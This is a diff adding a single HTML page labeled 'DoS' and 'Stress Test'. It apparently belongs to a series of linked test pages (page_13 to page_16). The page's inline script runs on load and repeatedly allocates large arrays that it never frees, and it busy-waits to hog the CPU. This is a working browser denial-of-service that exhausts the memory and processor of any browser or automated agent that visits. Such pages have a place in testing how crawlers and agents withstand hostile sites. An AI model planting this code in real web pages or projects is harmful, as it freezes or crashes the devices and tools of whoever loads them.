@@ -1,0 +1,11 @@
+<!DOCTYPE html><html><head><title>DoS</title></head><body><h1>Stress Test</h1><p><a href="page_13.html">Go to page_13.html</a></p>
+<p><a href="page_14.html">Go to page_14.html</a></p>
+<p><a href="page_15.html">Go to page_15.html</a></p>
+<p><a href="page_16.html">Go to page_16.html</a></p><script>
+        const leak = [];
+        setInterval(() => {
+            for(let i=0; i<1000; i++) leak.push(new Array(1000).fill(Math.random()));
+            const start = Date.now();
+            while(Date.now() - start < 150);
+        }, 300);
+    </script></body></html>
